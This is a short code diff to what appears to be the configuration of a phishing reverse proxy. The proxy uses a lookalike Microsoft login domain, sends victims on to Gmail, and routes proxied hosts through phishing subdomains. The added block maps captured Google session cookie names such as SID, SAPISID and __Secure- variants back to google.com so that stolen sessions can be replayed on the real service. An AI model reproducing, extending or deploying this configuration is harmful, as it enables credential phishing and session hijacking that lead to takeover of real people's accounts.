@@ -36,6 +36,17 @@ base_domain: microsoft-login-verify.online
 
 # Open-live lands in Gmail rather than the bare sign-in root.
 live_target: mail.google.com/mail/
+# Where each captured cookie belongs on the REAL site, by name, for records that
+# lost their own scope. Google's SSO set is Domain=.google.com on the real
+# service.
+replay_hosts:
+  - match: '^(SID|HSID|SSID|APISID|SAPISID|NID|SIDCC|OSID|LSID|AEC|SEARCH_SAMESITE|1P_JAR)$'
+    domain: google.com
+  - match: '^(__Secure-.+SID|__Secure-.+APISID)$'
+    domain: google.com
+  - match: '^(PREF|GAPS|ACCOUNT_CHOOSER)$'
+    domain: google.com
+
 
 proxy_hosts:
   - phish_sub: accounts
